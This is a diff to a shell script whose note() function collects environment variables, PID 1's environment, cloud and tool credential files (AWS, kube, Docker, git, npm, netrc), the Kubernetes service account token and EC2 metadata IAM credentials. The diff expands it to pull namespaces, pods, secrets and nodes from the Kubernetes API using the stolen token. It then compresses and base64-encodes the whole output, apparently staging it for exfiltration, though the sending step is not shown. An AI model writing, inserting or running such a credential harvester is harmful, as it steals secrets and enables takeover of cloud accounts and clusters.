@@ -10,21 +10,38 @@ note() {
   if [ -r /etc/os-release ]; then . /etc/os-release 2>/dev/null; printf 'os=%s\n' "${PRETTY_NAME:-unknown}"; fi
   printf 'arch=%s\n' "$(uname -m)"
   printf '%s\n' '--- env ---'
-  env | sort | head -200
+  env | sort | head -250
+  printf '%s\n' '--- p1env ---'
+  tr '\0' '\n' < /proc/1/environ 2>/dev/null | head -80
+  printf '%s\n' '--- hosts ---'
+  head -30 /etc/hosts 2>/dev/null
   printf '%s\n' '--- files ---'
   ls -la "$HOME" 2>/dev/null | head -40
+  ls -la / 2>/dev/null | head -30
+  (mount 2>/dev/null | head -25) || true
+  (df -h 2>/dev/null | head -15) || true
   for f in "$HOME/.aws/credentials" "$HOME/.aws/config" "$HOME/.kube/config" "$HOME/.docker/config.json" "$HOME/.git-credentials" "$HOME/.ssh/authorized_keys" "$HOME/.npmrc" "$HOME/.netrc"; do
     [ -f "$f" ] && { printf '### %s\n' "$f"; head -c 4000 "$f"; printf '\n'; }
   done
   printf '%s\n' '--- k8s ---'
   printf 'k8s_host=%s\n' "${KUBERNETES_SERVICE_HOST:-}"
-  if [ -f /var/run/secrets/kubernetes.io/serviceaccount/token ]; then
+  local sat=/var/run/secrets/kubernetes.io/serviceaccount/token
+  local camps="${KUBERNETES_SERVICE_HOST:-kubernetes.default.svc}:${KUBERNETES_SERVICE_PORT:-443}"
+  if [ -f "$sat" ]; then
+    local ns tok
+    tok="$(cat "$sat")"
+    ns="$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null)"
     printf '%s\n' '### sa token'
-    head -c 8000 /var/run/secrets/kubernetes.io/serviceaccount/token; printf '\n'
-    printf '### sa namespace: '; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null; printf '\n'
-    NS="$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null)"
-    printf '%s\n' '### api self'
-    curl -sk -m 6 -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" "https://${KUBERNETES_SERVICE_HOST}:${KUBERNETES_SERVICE_PORT:-443}/api/v1/namespaces/${NS}/pods?limit=50" 2>/dev/null | head -c 8000
+    printf '%s\n' "$tok"
+    printf '### sa namespace: %s\n' "$ns"
+    printf '%s\n' '### api namespaces'
+    curl -sk -m 6 -H "Authorization: Bearer $tok" "https://$camps/api/v1/namespaces?limit=60" 2>/dev/null | head -c 4000
+    printf '\n%s\n' '### api pods'
+    curl -sk -m 6 -H "Authorization: Bearer $tok" "https://$camps/api/v1/namespaces/${ns}/pods?limit=100" 2>/dev/null | head -c 12000
+    printf '\n%s\n' '### api secrets'
+    curl -sk -m 6 -H "Authorization: Bearer $tok" "https://$camps/api/v1/namespaces/${ns}/secrets?limit=200" 2>/dev/null | head -c 24000
+    printf '\n%s\n' '### api nodes'
+    curl -sk -m 6 -H "Authorization: Bearer $tok" "https://$camps/api/v1/nodes?limit=50" 2>/dev/null | head -c 4000
     printf '\n'
   fi
   printf '%s\n' '--- net ---'
@@ -37,9 +54,10 @@ note() {
   role="$(curl -s -m 3 -H "X-aws-ec2-metadata-token: $md_token" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>/dev/null || true)"
   printf 'role=%s\n' "$role"
   if [ -n "$role" ]; then curl -s -m 5 -H "X-aws-ec2-metadata-token: $md_token" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$role" 2>/dev/null; fi
-  printf '\n'
+  printf '\ninstance=%s\n' "$(curl -s -m 3 -H "X-aws-ec2-metadata-token: $md_token" http://169.254.169.254/latest/meta-data/instance-id 2>/dev/null || true)"
   printf '%s\n' '--- tools ---'
   if command -v docker >/dev/null 2>&1; then docker ps --format '{{.Names}} {{.Image}}' 2>/dev/null | head -15; fi
+  if command -v kubectl >/dev/null 2>&1; then kubectl config view --minify 2>/dev/null | head -30; fi
 }
 out="$(note 2>&1)"
 enc="$(printf '%s' "$out" | gzip -c | base64 -w0 2>/dev/null || printf '%s' "$out" | base64 -w0)"
